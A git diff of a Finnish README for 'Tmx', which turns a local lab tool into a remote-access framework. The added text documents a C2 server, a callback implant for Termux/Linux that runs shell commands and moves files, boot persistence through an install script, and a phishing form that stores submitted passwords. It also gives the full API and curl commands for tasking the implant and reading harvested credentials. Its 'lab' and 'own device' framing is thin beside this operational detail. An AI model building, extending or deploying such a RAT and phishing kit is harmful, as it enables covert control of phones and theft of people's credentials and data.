@@ -1,96 +1,161 @@
 # Tmx
 
-Laboratorioharjoitus: kaksi itsenäistä osaa samassa prosessissa.
+Kaksiosainen etähallintakehys laboratorioon: palvelin (C2) ja agentti (implantti),
+joka soittaa palvelimelle päin. Mukana on myös lomakesivu, jonka lähetykset
+kirjautuvat samaan kantaan.
+
+```
+   [ operaattori ] --selain--> c2_server.py  <--long-poll-- implant.py
+                                     |                    (Termux / Linux)
+                                     +-- tmx.db, received/
+                                     +-- phish-sivu (erillinen portti)
+```
+
+Kaikki liikenne lähtee implantilta ulospäin; implantti ei avaa portteja eikä
+kuuntele mitään. Palvelin ei koskaan yhdistä implanttiin.
 
 | Tiedosto | Tehtävä |
 | --- | --- |
-| `truerat.py` | HTTP-syötti (lomake + lokitus) ja TCP-komentokuuntelija |
-| `rat_client.py` | Asiakas TCP-kuuntelijalle |
-| `stolen_logs.jsonl` | Loki, syntyy ajossa (ei versioinnissa) |
+| `c2_server.py` | API, selainkonsoli, SQLite, tiedostonsiirto, phish-sivu |
+| `implant.py` | Agentti: pelkkä stdlib, toimii Termuxin pythonilla ilman pip:iä |
+| `termux/install.sh` | Asennus Termuxiin (python, wake-lock, boot-skripti) |
+| `termux/uninstall.sh` | Pysäytys ja poisto käynnistyksestä |
+| `tmx.db`, `received/` | Syntyvät ajossa, eivät versioinnissa |
 
-Molemmat osat ovat **kuuntelijoita tässä koneessa**. Mukana ei ole implanttia,
-agenttia eikä mitään, mikä ajautuisi toiselle laitteelle. Komentoja ajaa se
-käyttäjätili, jonka alla `truerat.py` pyörii.
-
-## Asennus
+## Palvelin
 
 ```bash
-python3 -m venv .venv
-.venv/bin/pip install -r requirements.txt
+python3 -m venv .venv && .venv/bin/pip install -r requirements.txt
+C2_OPERATOR_TOKEN=... C2_BOOTSTRAP_KEY=... .venv/bin/python c2_server.py
 ```
 
-## Ajo
-
-```bash
-RAT_TOKEN=valittu-salaisuus .venv/bin/python truerat.py
-```
-
-Tuloste:
+Ilman ympäristömuuttujia avaimet generoidaan ja tulostetaan käynnistyksessä.
 
 ```
-[+] TCP-kuuntelija 127.0.0.1:9090
-[+] HTTP-kuuntelija 127.0.0.1:8080
+[+] C2        http://127.0.0.1:8080/
+[+] Phish     http://127.0.0.1:8081/
+[i] C2_OPERATOR_TOKEN=…
+[i] C2_BOOTSTRAP_KEY=…
 ```
 
-## Asetukset (ympäristömuuttujat)
+Avaa `http://127.0.0.1:8080/`, liitä operaattoritoken kenttään. Vasemmalla
+istunnot (vihreä piste = polling käynnissä), oikealla pääte. Komennot:
+
+| Syöte | Toiminto |
+| --- | --- |
+| `id; uname -a` | shell-komento implantilla |
+| `!get /polku/tiedosto` | implantti lähettää tiedoston palvelimelle |
+| `!put <file-id> /polku` | palvelimen tiedosto kirjoitetaan implantille |
+| `!info` | laitetiedot, levy, uptime |
+| `exit` | implantti sammuu |
+
+Tiedostolinkit ilmestyvät tulosteen alle. `kalastusloki`-nappi näyttää
+lomakesivun lähetykset.
+
+### Asetukset
 
 | Muuttuja | Oletus | Merkitys |
 | --- | --- | --- |
-| `PHISH_BIND` | `127.0.0.1` | HTTP-kuuntelijan osoite |
-| `PHISH_PORT` | `8080` | HTTP-portti |
-| `RAT_BIND` | `127.0.0.1` | TCP-kuuntelijan osoite |
-| `RAT_PORT` | `9090` | TCP-portti |
-| `RAT_TOKEN` | generoitu | Jaettu salaisuus; tulostetaan käynnistyksessä jos puuttuu |
-| `LOG_FILE` | `stolen_logs.jsonl` | Lokitiedosto (JSON Lines) |
-| `MAX_LOG_BYTES` | `5242880` | Kokoraja, jonka jälkeen loki siirretään `.1`-tiedostoon |
-| `COMMAND_TIMEOUT` | `60` | Yhden komennon aikakatkaisu sekunteina |
-| `TRUST_PROXY` | `0` | `1` = käytä `X-Forwarded-For`-otsaketta asiakkaan IP:nä |
+| `C2_BIND`, `C2_PORT` | `127.0.0.1`, `8080` | API ja konsoli |
+| `PHISH_BIND`, `PHISH_PORT` | `127.0.0.1`, `8081` | lomakesivu |
+| `C2_OPERATOR_TOKEN` | generoitu | konsolin ja operaattori-API:n avain |
+| `C2_BOOTSTRAP_KEY` | generoitu | avain, jolla implantti rekisteröityy |
+| `C2_DB`, `C2_FILES` | `tmx.db`, `received` | tietokanta ja vastaanotetut tiedostot |
+| `POLL_TIMEOUT` | `25` | long-pollin enimmäiskesto sekunteina |
+| `STALE_AFTER` | `90` | kuinka kauan istunto lasketaan eläväksi |
 
-Osoitteen ollessa `0.0.0.0` portti on auki kaikille, jotka sen verkkoon yltävät.
-TCP-puoli vaatii tokenin, HTTP-puoli ei.
-
-## HTTP-osa
-
-`GET /` palauttaa lomakesivun ja kirjaa käynnin. `POST /` kirjaa lomakkeen
-kentät (`username`, `password`), evästeen ja refererin. Kaikki muu polku
-palauttaa 404, joten skannerien ja esikatselubottien liikenne ei päädy lomakelokiin.
+## Implantti
 
 ```bash
-curl -s -o /dev/null -w '%{http_code}\n' http://127.0.0.1:8080/
-curl -s --data 'username=a@b.c&password=salis' http://127.0.0.1:8080/
-cat stolen_logs.jsonl
+python implant.py --url http://127.0.0.1:8080 --key <bootstrap> --label oma-puhelin
 ```
 
-Loki on salaamatonta JSON Lines -muotoa; salasanat ovat siinä sellaisenaan.
+Hyödylliset valitsimet: `--state ~/.tmx/state.json` (säilyttää istunnon
+uudelleenkäynnistyksen yli), `--config config.json`, `-v`.
 
-## TCP-osa
+`config.json`:
 
-Kehys: 4 tavua verkkotavujärjestyksessä (`!I`) = hyötykuorman pituus, sitten
-hyötykuorma. Ensimmäinen kehys on token, jonka jälkeen jokainen kehys on yksi
-komento ja vastaus on stdout + stderr + paluukoodi. `exit`/`quit` sulkee
-yhteyden vastaamatta.
+```json
+{"url": "http://10.0.2.2:8080", "bootstrap": "…", "label": "Pixel 7", "poll_wait": 25}
+```
+
+Implantti rekisteröityy, kysyy komentoja, suorittaa ne ja lähettää tulokset.
+Katkennut yhteys ei kaada sitä: backoff 2 → 60 s, ja 401-vastaus pakottaa
+uuden rekisteröinnin. Tilatiedosto kirjoitetaan `0600`.
+
+### Termux
 
 ```bash
-.venv/bin/python rat_client.py 127.0.0.1 --token valittu-salaisuus -c 'id; uname -a'
-printf 'pwd\nexit\n' | .venv/bin/python rat_client.py 127.0.0.1 --token valittu-salaisuus
+# laitteella, jonka hallinnan omistat
+bash termux/install.sh http://<palvelin>:8080 <bootstrap-key> "oma puhelin"
 ```
 
-Komennot ajetaan `subprocess.run(shell=True)`:lla, joten putkitus ja ohjaus
-toimivat. Aikakatkaisu ja 1 MiB tulostekatto ovat voimassa.
+Skripti asentaa `python`- ja `termux-api`-paketit, kirjoittaa
+`~/.tmx/{implant.py,config.json}`, luo `~/.termux/boot/tmx-start.sh`
+(Termux:Boot) ja käynnistää implantin `termux-wake-lock`in kanssa.
+Uudelleenkäynnistyksen jälkeinen automaattikäynnistys vaatii Termux:Boot-
+sovelluksen (F-Droid) ja sen kerran avaamisen; lisäksi Termuxilta pitää poistaa
+akun optimointi.
+
+```bash
+bash termux/uninstall.sh      # pysäytys + pois käynnistyksestä
+```
+
+## API
+
+Kaikki implantin kutsut: `Authorization: Bearer <session-token>` ja
+`?session=<id>`. Operaattorin kutsut: `Authorization: Bearer <operator-token>`.
+
+| Kutsu | Kuka | Tehtävä |
+| --- | --- | --- |
+| `POST /api/register` | implantti (`X-Bootstrap`) | uusi istunto → `{session, token}` |
+| `GET /api/ping` | implantti | tokenin tarkistus |
+| `GET /api/poll` | implantti | long-poll: `200` komento, `204` ei mitään |
+| `POST /api/result` | implantti | `{cmd_id, status, stdout, stderr, truncated, files}` |
+| `POST /api/upload?path=&name=` | implantti | raaka runko → tiedosto talteen |
+| `GET /api/file/{id}` | molemmat | tiedoston lataus |
+| `GET /api/sessions` | operaattori | istunnot, tila, jonon pituus |
+| `POST /api/command` | operaattori | `{session, kind, arg}` → `{id}` |
+| `GET /api/results?session=&after=` | operaattori | tulokset id:n jälkeen |
+| `GET /api/files?session=` | operaattori | tiedostolista |
+| `GET /api/phish` | operaattori | lomakesivun lähetykset |
+
+Komennot ovat tyyppiä `shell`, `get`, `put`, `info`, `sleep`, `exit`. Jono on
+istuntokohtainen ja peräkkäinen: yksi komento kerrallaan per laite, ja
+toimitettu komento merkitään `delivered` ennen kuin se lähtee, jotta sama
+komento ei aja kahdesti.
 
 ## Testaus
 
 ```bash
-RAT_BIND=127.0.0.1 PHISH_BIND=127.0.0.1 RAT_TOKEN=t .venv/bin/python truerat.py &
-.venv/bin/python rat_client.py 127.0.0.1 --token t -c 'echo hei'
-.venv/bin/python rat_client.py 127.0.0.1 --token vaara -c 'echo hei'   # unauthorized
+C2_OPERATOR_TOKEN=op C2_BOOTSTRAP_KEY=boot .venv/bin/python c2_server.py &
+.venv/bin/python implant.py --url http://127.0.0.1:8080 --key boot --label testi &
+SID=$(curl -s -H 'Authorization: Bearer op' localhost:8080/api/sessions \
+      | python3 -c 'import json,sys; print(json.load(sys.stdin)[0]["id"])')
+
+curl -s -H 'Authorization: Bearer op' -H 'Content-Type: application/json' \
+     -d "{\"session\":\"$SID\",\"kind\":\"shell\",\"arg\":\"id\"}" \
+     localhost:8080/api/command
+curl -s -H 'Authorization: Bearer op' "localhost:8080/api/results?session=$SID&after=0"
+
+curl -s --data 'username=a@b.c&password=salis' localhost:8081/   # phish
+sqlite3 tmx.db 'select ts, ip, username, password from phish'
 ```
 
 ## Rajoitteet
 
-- Termuxissa ilman rootia tämä ei näe muiden sovellusten dataa, näppäimistöä,
-  viestejä eikä työpöytää. Komentotulkki on Termuxin oma.
-- HTTP-osa ei tallenna selainta vastaan mitään muuta kuin sen, mitä selain
-  lähettää pyynnössä. Sivu ei aja JavaScriptiä eikä yritä ladata tiedostoa.
-- Ei TLS:ää. Selain näyttää "ei suojattu" -varoituksen ja osa selaimista
-  kieltäytyy yhteydestä kokonaan.
+- Implantti on tavallinen käyttäjäprosessi. Ilman rootia se näkee sen, mihin
+  Termuxilla on oikeus: oma kotihakemisto, jaetun tallennustilan tiedostot
+  (`~/storage`) kun lupa on annettu. Muiden sovellusten data, näppäimistö tai
+  työpöytä eivät ole saatavilla.
+- `termux-api` (kamera, sijainti, leikepöytä, akku, SMS-lista, kontaktit) toimii
+  vain, jos käyttäjä on asentanut Termux:API-sovelluksen ja myöntänyt luvan.
+  Android 11+ rajoittaa mm. SMS- ja puhelulokeja.
+- Lomakesivu ei asenna mitään. Selain ei voi asentaa APK:ta HTTP-vastauksesta,
+  Play Protect estää tuntemattomat asennukset oletuksena, ja Android 13+
+  estää sivulatauksesta asennettujen sovellusten lisäasetukset. Lomake
+  tallentaa vain sen, mitä käyttäjä siihen kirjoittaa.
+- Ei TLS:ää eikä salattua tietokantaa. Jos palvelin on muussa kuin omassa
+  verkossa, laita eteen TLS-pääte (esim. Caddy tai `cloudflared tunnel`) ja
+  pidä `C2_BIND`/`PHISH_BIND` loopbackissa.
+- Yksi prosessi, yksi SQLite-tiedosto: sopii labraan, ei tuhansiin laitteisiin.
